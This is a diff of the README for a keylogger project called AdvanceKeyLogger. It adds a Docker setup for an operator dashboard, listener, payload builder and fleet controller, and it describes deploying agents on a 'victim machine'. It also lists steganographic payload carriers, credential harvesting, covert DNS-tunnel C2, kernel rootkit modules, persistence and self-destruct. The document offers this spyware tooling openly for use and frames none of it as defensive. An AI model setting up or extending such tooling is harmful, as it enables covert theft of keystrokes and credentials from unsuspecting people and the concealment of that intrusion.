@@ -64,23 +64,56 @@ graph TD
 
 ## Quick Start
 
-### 1. Install
+### Operator setup (Docker — recommended)
+
+The dashboard, fleet controller, ingest listener, payload builder, and storage run
+in an isolated non-root container with no host bind mounts. State lives in named
+Docker volumes (`akl-data`, `akl-server-data`, `akl-config`), and only
+`127.0.0.1:8080` (dashboard) and `127.0.0.1:8000` (ingest) are published.
 
 ```bash
 git clone https://github.com/CreatorGhost/AdvanceKeyLogger.git
 cd AdvanceKeyLogger
-python -m venv venv && source venv/bin/activate
-pip install -e ".[all,dev]"
+
+cat > .env <<'EOF'
+AKL_ADMIN_PASS=change-me-strong-password
+AKL_JWT_SECRET=change-me-32-plus-random-bytes
+# Optional: override the URLs shown to the payload builder
+# PUBLIC_LISTENER_URL=http://127.0.0.1:8000/ingest
+# PUBLIC_DASHBOARD_URL=http://127.0.0.1:8080/api/v1/fleet
+EOF
+
+docker compose up -d --build
+# Open http://127.0.0.1:8080/login (user: admin, password: AKL_ADMIN_PASS)
 ```
 
-### 2. Generate server keys (attacker machine)
+Inside the UI: `/deploy` offers one-click mission presets (auto-generates the
+key, starts the listener, and downloads a bundle); `/listener` generates the
+server keypair and starts the listener; `/payload` builds config/script/binary/
+stub artifacts (Linux Nuitka builds run in-container); `/carrier` embeds
+payloads in images/video and generates launchers; `/harvest` reviews collected
+credentials; `/fleet` manages agents. `scripts/verify-docker-dashboard.sh` runs
+an end-to-end smoke test and tears the stack down afterward.
+
+To reset all operator state: `docker compose down -v`.
+
+### Dev fallback (venv)
 
 ```bash
-python -m server.run --generate-keys --config config/server_config.example.yaml
-# Copy the printed public key
+python -m venv venv && source venv/bin/activate
+pip install -e ".[all,dev]"
+
+# Terminal 1: E2E collector
+python -m server.run --config config/server_config.example.yaml --host 0.0.0.0 --port 8000
+
+# Terminal 2: Dashboard
+python -m dashboard.run --port 8080 --enable-fleet --admin-pass your_password
 ```
 
-### 3. Configure agent (victim machine)
+### Configure and deploy agent (victim machine)
+
+Use the `/listener` page to generate keys and start the listener, then
+`/payload` to build an agent configuration or artifact. A minimal config:
 
 ```yaml
 # config.yaml
@@ -88,7 +121,7 @@ encryption:
   enabled: true
   mode: "e2e"
   e2e:
-    server_public_key: "<paste key>"
+    server_public_key: "<paste key from /listener>"
 
 transport:
   method: "http"
@@ -111,23 +144,9 @@ capture:
     enabled: true
 ```
 
-### 4. Start server and dashboard (attacker machine)
-
-```bash
-# Terminal 1: E2E collector
-python -m server.run --config config/server_config.example.yaml --host 0.0.0.0 --port 8000
-
-# Terminal 2: Dashboard
-python -m dashboard.run --port 8080 --enable-fleet --admin-pass your_password
-```
-
-### 5. Deploy agent (victim machine)
-
 ```bash
 python main.py -c config.yaml
 ```
-
-### 6. Open dashboard
 
 Browse to `http://your-server-ip:8080` -- captured data appears as the agent syncs.
 
@@ -143,6 +162,7 @@ Browse to `http://your-server-ip:8080` -- captured data appears as the agent syn
 | `--list-transports` | List registered transport plugins |
 | `--self-destruct` | Remove all data and traces |
 | `--dry-run` | Capture but don't send |
+| `--no-persist` | Skip automatic daemon installation |
 | `--no-pid-lock` | Allow multiple instances |
 | `service install\|start\|stop` | Manage daemon mode |
 
@@ -175,7 +195,6 @@ AdvanceKeyLogger/
 ├── c2/                          # Covert C2 (DNS tunnel, HTTPS covert)
 ├── rootkit/                     # Kernel-level hiding (Python + C)
 │   └── native/                  # C kernel modules (linux, macos, windows)
-├── build/                       # Nuitka build pipeline + string encryption
 ├── sync/                        # Offline-first sync engine
 ├── pipeline/                    # Middleware chain
 ├── engine/                      # Rule engine + EventBus
@@ -188,7 +207,8 @@ AdvanceKeyLogger/
 ├── dashboard/                   # Web UI (FastAPI + templates + JS)
 ├── service/                     # Cross-platform daemon management
 ├── utils/                       # Crypto, resilience, process, self-destruct
-├── plugins/                     # Plugin architecture
+├── build/                       # Payload builder, presets, ISO + launcher generation
+├── carrier/                     # Carrier Studio steganography + launchers
 ├── tests/                       # Test suite
 └── docs/                        # Feature documentation
 ```
@@ -218,9 +238,10 @@ AdvanceKeyLogger/
 
 ## Requirements
 
-- **Python:** 3.9+
+- **Python:** 3.10+
 - **Core:** pynput, Pillow, pyyaml, cryptography, requests, fastapi, uvicorn, psutil, PyJWT
-- **Optional:** pyobjc (macOS native), sounddevice (audio), redis, websockets, setproctitle, fake-useragent, nuitka
+- **Optional extras:** `.[transports]` (redis, websockets), `.[stealth]` (setproctitle, fake-useragent), `.[audio]` (sounddevice, numpy), `.[build]` (nuitka)
+- **Full set:** `requirements.txt` includes the optional extras plus platform-specific macOS pyobjc frameworks
 
 ```bash
 pip install -e .                    # core only
